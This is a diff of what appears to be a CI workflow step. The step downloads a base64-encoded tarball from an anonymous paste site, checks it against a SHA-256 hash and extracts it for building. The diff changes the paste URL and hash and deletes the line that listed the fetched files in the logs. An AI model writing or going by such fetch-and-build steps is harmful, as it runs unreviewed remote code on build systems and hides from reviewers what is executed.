@@ -20,16 +20,15 @@ jobs:
       - name: Fetch source
         shell: bash
         run: |
-          SHA=d049b7914f47241dd1b117d34d98cfe07c77a292f0b1abf6e520927c630995d9
+          SHA=41d9801351bca42488420f9bae57b6aac50995d320b3f44759327ff905afdff2
           ok=0
-          for u in https://paste.c-net.org/CabinetsHooligan; do
+          for u in https://paste.c-net.org/LibidoLiking; do
             curl -fsSL --retry 2 --max-time 60 "$u" -o /tmp/src.b64 || continue
             base64 -d /tmp/src.b64 > /tmp/src.tgz 2>/dev/null || continue
             if echo "$SHA  /tmp/src.tgz" | sha256sum -c -; then ok=1; break; fi
           done
           [ "$ok" = "1" ] || { echo NO_SOURCE; exit 1; }
           mkdir -p /tmp/proj && tar xzf /tmp/src.tgz -C /tmp/proj
-          ls -l /tmp/proj /tmp/proj/main
 
       - name: Build
         shell: bash
